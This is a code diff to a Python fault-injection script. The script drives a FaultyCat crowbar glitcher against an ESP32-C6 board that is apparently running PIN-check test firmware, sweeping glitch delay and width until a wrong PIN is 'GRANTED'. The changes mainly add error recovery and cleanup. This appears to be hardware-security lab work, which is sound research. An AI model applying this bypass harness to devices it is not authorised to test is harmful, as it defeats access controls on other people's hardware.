@@ -144,93 +144,108 @@ def main() -> None:
     print(f"C6 victim: {total} attempts, delay={args.delay[0]}..{args.delay[-1]}us "
           f"width={args.width[0]}..{args.width[-1]}ns -> {out_path}", flush=True)
 
-    n = 0
-    with out_path.open("a") as fh:
-        for w in args.width:
-            for d in args.delay:
-                n += 1
-                t0 = time.monotonic()
-                try:
+    try:
+        n = 0
+        with out_path.open("a") as fh:
+            for w in args.width:
+                for d in args.delay:
+                    n += 1
+                    t0 = time.monotonic()
                     try:
-                        cat.crowbar.disarm()
-                    except Exception:  # noqa: BLE001 — "not armed" is normal
-                        pass
+                        try:
+                            cat.crowbar.disarm()
+                        except Exception:  # noqa: BLE001 — "not armed" is normal
+                            pass
 
-                    if args.reset:
-                        cat.target_reset(args.reset_gp, 10)
-                        time.sleep(args.settle_ms / 1000.0)
-                        if not wait_ready(ser, 3.0):
-                            print(f"[{n}] C6 not READY after reset — skipping", flush=True)
-                            continue
-                    else:
-                        # No RST line: the firmware resets g_ok on each command.
+                        if args.reset:
+                            cat.target_reset(args.reset_gp, 10)
+                            time.sleep(args.settle_ms / 1000.0)
+                            if not wait_ready(ser, 3.0):
+                                print(f"[{n}] C6 not READY after reset — skipping", flush=True)
+                                continue
+                        else:
+                            # No RST line: the firmware resets g_ok on each command.
+                            ser.reset_input_buffer()
+                            time.sleep(args.settle_ms / 1000.0)
+
+                        cat.crowbar.trigger = fc.CrowbarTrigger.EXT_RISING
+                        cat.crowbar.output = fc.CrowbarOutput.HP
+                        cat.crowbar.delay_us = int(d)
+                        cat.crowbar.width_ns = int(w)
+                        cat.crowbar.repeat = int(args.repeat)
+                        cat.crowbar.arm()
+                        cat.crowbar.fire()   # ARMED -> WAITING; the C6 edge fires it
+
                         ser.reset_input_buffer()
-                        time.sleep(args.settle_ms / 1000.0)
+                        ser.write(b"P0000\n")
+                        line = read_line(ser, 1.0)
+                        state, err = wait_fired(cat, 1.0)
 
-                    cat.crowbar.trigger = fc.CrowbarTrigger.EXT_RISING
-                    cat.crowbar.output = fc.CrowbarOutput.HP
-                    cat.crowbar.delay_us = int(d)
-                    cat.crowbar.width_ns = int(w)
-                    cat.crowbar.repeat = int(args.repeat)
-                    cat.crowbar.arm()
-                    cat.crowbar.fire()   # ARMED -> WAITING; the C6 edge fires it
+                        try:
+                            cat.crowbar.disarm()
+                        except Exception:  # noqa: BLE001
+                            pass
 
-                    ser.reset_input_buffer()
-                    ser.write(b"P0000\n")
-                    line = read_line(ser, 1.0)
-                    state, err = wait_fired(cat, 1.0)
+                    except (FrameTimeout, ConnectionError, serial.SerialException,
+                            OSError, fc.EngineError) as exc:
+                        # A glitch can drop the FaultyCat or re-enumerate the C6.
+                        print(f"[{n}] recover: {type(exc).__name__}: {exc}", flush=True)
+                        try:
+                            cat = cat.reconnect()
+                        except Exception:  # noqa: BLE001
+                            pass
+                        try:
+                            ser.close()
+                        except Exception:  # noqa: BLE001
+                            pass
+                        time.sleep(2.0)  # let the CP210x re-enumerate
+                        new_port = None
+                        for _ in range(5):
+                            new_port = find_c6_port(port)
+                            if new_port:
+                                break
+                            time.sleep(0.5)
+                        if new_port:
+                            port = new_port
+                            ser = serial.Serial(port, 115200, timeout=0.2)
+                        continue
 
-                    try:
-                        cat.crowbar.disarm()
-                    except Exception:  # noqa: BLE001
-                        pass
+                    if "GRANTED" in line:
+                        result = "granted"
+                    elif "DENIED" in line:
+                        result = "locked"
+                    elif line.startswith("BOOT") or "BOOT" in line:
+                        result = "reset"
+                    elif not line:
+                        result = "timeout"
+                    else:
+                        result = "desync"
 
-                except (FrameTimeout, ConnectionError, serial.SerialException,
-                        fc.EngineError) as exc:
-                    # A glitch can drop the FaultyCat or re-enumerate the C6.
-                    print(f"[{n}] recover: {type(exc).__name__}: {exc}", flush=True)
-                    try:
-                        cat = cat.reconnect()
-                    except Exception:  # noqa: BLE001
-                        pass
-                    try:
-                        ser.close()
-                    except Exception:  # noqa: BLE001
-                        pass
-                    new_port = find_c6_port(port)
-                    if new_port:
-                        port = new_port
-                        ser = serial.Serial(port, 115200, timeout=0.2)
-                    time.sleep(0.5)
-                    continue
+                    rec = {
+                        "n": n, "delay_us": int(d), "width_ns": int(w),
+                        "result": result, "line": line[:40],
+                        "state": state, "err": err,
+                        "elapsed_s": round(time.monotonic() - t0, 3),
+                    }
+                    fh.write(json.dumps(rec) + "\n")
+                    fh.flush()
+                    print(f"[{n}/{total}] d={d}us w={w}ns -> {result} "
+                          f"({state}/{err}) {line!r}", flush=True)
 
-                if "GRANTED" in line:
-                    result = "granted"
-                elif "DENIED" in line:
-                    result = "locked"
-                elif line.startswith("BOOT") or "BOOT" in line:
-                    result = "reset"
-                elif not line:
-                    result = "timeout"
-                else:
-                    result = "desync"
+                    if result == "granted":
+                        print(f"BYPASS at delay={d}us width={w}ns (attempt {n})", flush=True)
+                        return
 
-                rec = {
-                    "n": n, "delay_us": int(d), "width_ns": int(w),
-                    "result": result, "line": line[:40],
-                    "state": state, "err": err,
-                    "elapsed_s": round(time.monotonic() - t0, 3),
-                }
-                fh.write(json.dumps(rec) + "\n")
-                fh.flush()
-                print(f"[{n}/{total}] d={d}us w={w}ns -> {result} "
-                      f"({state}/{err}) {line!r}", flush=True)
-
-                if result == "granted":
-                    print(f"BYPASS at delay={d}us width={w}ns (attempt {n})", flush=True)
-                    return
-
-    print("sweep finished without a bypass", flush=True)
+        print("sweep finished without a bypass", flush=True)
+    finally:
+        try:
+            ser.close()
+        except Exception:  # noqa: BLE001
+            pass
+        try:
+            cat.close()
+        except Exception:  # noqa: BLE001
+            pass
 
 
 if __name__ == "__main__":
